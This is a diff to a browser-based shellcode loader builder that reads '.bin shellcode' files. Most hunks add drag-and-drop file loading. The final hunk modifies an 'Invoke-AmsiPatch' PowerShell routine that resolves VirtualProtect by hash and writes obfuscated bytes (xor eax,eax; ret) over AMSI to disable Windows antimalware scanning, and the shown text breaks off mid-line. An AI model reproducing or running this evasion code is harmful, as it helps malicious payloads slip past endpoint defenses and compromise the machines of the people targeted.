@@ -15,9 +15,10 @@ label{display:block;color:#8b949e;font-size:0.72rem;margin-bottom:4px;margin-top
 label:first-of-type{margin-top:0}
 input[type=text],input[type=number],select{width:100%;background:#0d1117;border:1px solid #30363d;border-radius:4px;color:#c9d1d9;padding:7px 9px;font-family:monospace;font-size:0.8rem}
 input[type=file]{display:none}
-.file-btn{display:block;width:100%;padding:14px;background:#0d1117;border:1px dashed #30363d;border-radius:4px;text-align:center;cursor:pointer;color:#8b949e;font-size:0.8rem;transition:all .2s}
+.file-btn{display:block;width:100%;padding:14px;background:#0d1117;border:1px dashed #30363d;border-radius:4px;text-align:center;cursor:pointer;color:#8b949e;font-size:0.8rem;transition:all .2s;user-select:none}
 .file-btn:hover{border-color:#58a6ff;color:#58a6ff}
 .file-btn.loaded{border-color:#3fb950;color:#3fb950;border-style:solid}
+.file-btn.drag{border-color:#58a6ff;color:#58a6ff;background:#0d1f33}
 button{background:#238636;border:none;border-radius:4px;color:#fff;cursor:pointer;font-family:monospace;font-size:0.82rem;padding:9px 16px;transition:background .2s;width:100%;margin-top:8px}
 button:hover{background:#2ea043}
 button.sec{background:#21262d;border:1px solid #30363d}
@@ -45,8 +46,8 @@ textarea{width:100%;background:#0d1117;border:1px solid #30363d;border-radius:4p
 
   <div class="card">
     <h2>Input</h2>
-    <label class="file-btn" id="fileLabel" for="fileInput">Drop .bin shellcode or click to browse</label>
-    <input type="file" id="fileInput" accept=".bin">
+    <div class="file-btn" id="fileLabel" onclick="document.getElementById('fileInput').click()">Drop .bin shellcode or click to browse</div>
+    <input type="file" id="fileInput" accept=".bin,.raw,*">
     <div class="info-row">
       <div class="info-item">Size: <span id="infoSize">-</span></div>
       <div class="info-item">Status: <span id="infoStatus">No file</span></div>
@@ -123,8 +124,8 @@ function log(msg, type='info'){
 }
 function prog(p){ document.getElementById('progressBar').style.width=p+'%' }
 
-document.getElementById('fileInput').addEventListener('change',e=>{
-  const f=e.target.files[0]; if(!f) return
+function loadFile(f){
+  if(!f) return
   const r=new FileReader()
   r.onload=ev=>{
     rawBytes=new Uint8Array(ev.target.result)
@@ -136,6 +137,18 @@ document.getElementById('fileInput').addEventListener('change',e=>{
     log('Loaded: '+f.name+' — '+rawBytes.length+' bytes','ok')
   }
   r.readAsArrayBuffer(f)
+}
+
+document.getElementById('fileInput').addEventListener('change',e=>loadFile(e.target.files[0]))
+
+const dropZone=document.getElementById('fileLabel')
+dropZone.addEventListener('dragover',e=>{e.preventDefault();dropZone.classList.add('drag')})
+dropZone.addEventListener('dragleave',e=>{dropZone.classList.remove('drag')})
+dropZone.addEventListener('drop',e=>{
+  e.preventDefault()
+  dropZone.classList.remove('drag')
+  const f=e.dataTransfer.files[0]
+  if(f) loadFile(f)
 })
 
 function djb2(str){
@@ -451,9 +464,4 @@ function Invoke-AmsiPatch {
     $vpPtr =Get-ProcByHash "kernel32.dll" ([uint32]${h_VP})
     $vpType=New-DelegateType ([bool]) @([IntPtr],[UIntPtr],[UInt32],[UInt32].MakeByRefType())
     $VP    =New-Delegate $vpPtr $vpType
-    $p1=[byte]((Get-ChaosInt -seed 1.414 -iterations 20 -modulo 512) -bxor ((Get-ChaosInt -seed 1.414 -iterations 20 -modulo 512) -bxor 0x31))
-    $p2=[byte]((Get-ChaosInt -seed 2.828 -iterations 20 -modulo 512) -bxor ((Get-ChaosInt -seed 2.828 -iterations 20 -modulo 512) -bxor 0xC0))
-    $p3=[byte]((Get-ChaosInt -seed 5.656 -iterations 20 -modulo 512) -bxor ((Get-ChaosInt -seed 5.656 -iterations 20 -modulo 512) -bxor 0xC3))
-    $patch=[byte[]]@($p1,$p2,$p3)
-    $old=[UInt32]0
-    $VP.Invoke($amsiAddr,[UIntPtr]3,[UInt32]0x40,[ref]$old
+    $p1=[byte
